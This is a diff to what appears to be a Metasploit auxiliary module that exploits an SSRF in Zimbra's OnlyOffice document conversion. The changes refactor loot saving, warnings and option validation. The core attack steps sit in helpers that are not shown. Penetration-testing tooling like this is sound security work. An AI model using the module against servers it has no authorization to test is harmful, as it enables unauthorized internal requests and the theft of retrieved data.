@@ -105,10 +105,12 @@ class MetasploitModule < Msf::Auxiliary
       result = zimbra_onlyoffice_conversion_pdf(context, @conversion_key, timeout: datastore['CONVERSION_TIMEOUT'])
       fail_for_result!(result, 'PDF retrieval')
 
-      path = zimbra_store_loot('zimbra.onlyoffice.ssrf', 'application/pdf', rhost, result[:data], 'converted-response.pdf', 'OnlyOffice-converted SSRF response', @onlyoffice_service)
+      saved = zimbra_store_loot('zimbra.onlyoffice.ssrf', 'application/pdf', rhost, result[:data], 'converted-response.pdf', 'OnlyOffice-converted SSRF response', @onlyoffice_service)
+      path = saved.fetch(:path)
+      zimbra_print_loot_warning(saved)
+      print_good("Saved #{result[:data].bytesize} converted bytes to #{path}")
       proof = 'An editor JWT retrieved the converted response to an unsigned operator-selected source URL'
       report_vuln(host: rhost, name: fullname, refs: references, info: proof, service: @onlyoffice_service)
-      print_good("Saved #{result[:data].bytesize} converted bytes to #{path}")
       print_status("Conversion #{@conversion_key} remains until normal OnlyOffice expiry")
     ensure
       cleanup_owned_state
@@ -136,9 +138,13 @@ class MetasploitModule < Msf::Auxiliary
       return 'Set exactly one of PUBLIC_DOC or PUBLIC_OWNER' unless datastore['PUBLIC_DOC'].present? ^ datastore['PUBLIC_OWNER'].present?
       return 'PUBLIC_DOC must be an encoded document locator' if datastore['PUBLIC_DOC'].present? && !datastore['PUBLIC_DOC'].match?(LOCATOR_PATTERN)
       return 'SCAN_MAX must be between 256 and 1,000,000' unless datastore['SCAN_MAX'].to_i.between?(256, 1_000_000)
-      return zimbra_account_name_error(datastore['PUBLIC_OWNER'], 'PUBLIC_OWNER') if datastore['PUBLIC_OWNER'].present?
+
+      if datastore['PUBLIC_OWNER'].present?
+        error = zimbra_account_name_error(datastore['PUBLIC_OWNER'], 'PUBLIC_OWNER')
+        return error if error
+      end
     end
-    nil
+    zimbra_loot_directory_error
   end
 
   def authenticate
@@ -170,7 +176,9 @@ class MetasploitModule < Msf::Auxiliary
     @owned_document = { name: "#{Rex::Text.rand_text_hex(24).downcase}.docx", data: zimbra_onlyoffice_docx(Rex::Text.rand_text_alphanumeric(32)) }
     receipt = zimbra_onlyoffice_document_recovery_record(@owned_document, account: info[:name], account_uuid: info[:id])
     begin
-      @document_receipt = zimbra_store_loot('zimbra.onlyoffice.document.recovery', 'application/json', rhost, JSON.pretty_generate(receipt), 'zimbra-onlyoffice-document-recovery.json', 'OnlyOffice temporary-document recovery', @onlyoffice_service)
+      saved = zimbra_store_loot('zimbra.onlyoffice.document.recovery', 'application/json', rhost, JSON.pretty_generate(receipt), 'zimbra-onlyoffice-document-recovery.json', 'OnlyOffice temporary-document recovery', @onlyoffice_service)
+      @document_receipt = saved.fetch(:path)
+      zimbra_print_loot_warning(saved)
     rescue IOError, SystemCallError => e
       elog('Could not save the OnlyOffice document recovery receipt', error: e)
       return { status: :bad_config, reason: 'Could not save the document recovery receipt; no upload was attempted' }
